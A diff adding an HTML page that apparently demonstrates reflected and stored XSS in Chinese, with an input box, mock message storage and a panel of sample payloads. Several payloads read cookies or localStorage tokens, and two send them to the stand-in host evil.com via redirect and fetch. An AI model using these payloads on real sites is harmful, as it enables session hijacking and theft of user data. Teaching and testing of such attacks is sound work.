@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>xss演示</title>
+  </head>
+  <body>
+    <h1>XSS攻击演示</h1>
+
+    <div
+      style="
+        border: 2px solid #ff0000;
+        padding: 20px;
+        margin: 10px;
+        background: #ffe6e6;
+      "
+    >
+      <h2>🚨 反射型XSS (Reflected XSS)</h2>
+      <p>输入恶意脚本，点击"立即执行"会直接执行脚本</p>
+      <input
+        type="text"
+        id="input"
+        placeholder="输入XSS攻击代码..."
+        style="width: 400px; padding: 5px"
+      />
+      <button id="button">立即执行</button>
+      <div
+        id="content"
+        style="
+          margin-top: 10px;
+          border: 1px solid #ccc;
+          padding: 10px;
+          min-height: 50px;
+        "
+      ></div>
+    </div>
+
+    <div
+      style="
+        border: 2px solid #ff6600;
+        padding: 20px;
+        margin: 10px;
+        background: #fff3e6;
+      "
+    >
+      <h2>💾 存储型XSS (Stored XSS)</h2>
+      <p>保存恶意脚本到"数据库"，当其他用户查看时会执行</p>
+      <button id="saveBtn">保存消息</button>
+      <button id="loadBtn">加载所有消息</button>
+      <div
+        id="savedContent"
+        style="
+          margin-top: 10px;
+          border: 1px solid #ccc;
+          padding: 10px;
+          min-height: 50px;
+        "
+      ></div>
+    </div>
+
+    <div
+      style="
+        border: 2px solid #0066ff;
+        padding: 20px;
+        margin: 10px;
+        background: #e6f2ff;
+      "
+    >
+      <h2>🎯 常见XSS攻击示例</h2>
+      <h3>反射型XSS测试用例：</h3>
+      <code>&lt;script&gt;alert('Hello XSS!')&lt;/script&gt;</code><br />
+      <code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code><br />
+      <code
+        >&lt;script&gt;alert(localStorage.getItem('token'))&lt;/script&gt;</code
+      ><br />
+      <code>&lt;img src="x" onerror="alert('XSS via img!')"&gt;</code><br />
+      <code
+        >&lt;script&gt;document.body.style.backgroundColor='red'&lt;/script&gt;</code
+      ><br />
+
+      <h3>存储型XSS测试用例：</h3>
+      <code>&lt;script&gt;alert('存储型XSS攻击!')&lt;/script&gt;</code><br />
+      <code
+        >&lt;script&gt;window.location='https://evil.com?cookie='+document.cookie&lt;/script&gt;</code
+      ><br />
+      <code
+        >&lt;img src="x"
+        onerror="fetch('https://evil.com/steal?data='+btoa(localStorage.getItem('userInfo')))"&gt;</code
+      ><br />
+    </div>
+    <script src="index.js"></script>
+    <script>
+      console.log(document.cookie);
+      console.log(localStorage.getItem("token"));
+    </script>
+  </body>
+</html>
